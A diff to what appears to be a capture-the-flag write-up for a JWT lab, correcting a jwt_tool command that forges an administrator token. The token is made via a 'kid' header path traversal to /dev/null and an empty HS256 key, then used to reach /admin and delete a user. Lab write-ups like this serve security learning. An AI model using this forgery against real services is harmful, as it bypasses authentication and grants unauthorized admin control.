@@ -206,7 +206,7 @@
     1. Log in as `wiener:peter`.
     2. Run:
         ```sh
-        python3 jwt_tool <JWT> -I -hc kid -hv '../../../../../dev/null' -pc sub -pv administrator -S hs256 -p ''
+        python3 jwt_tool.py <JWT> -I -hc kid -hv '../../../../../dev/null' -pc sub -pv administrator -S hs256 -p ''
         ```
     3. Set the JWT as the cookie for the rest of the *requests*.
     4. Go to `/admin` panel and delete poor `carlos`.
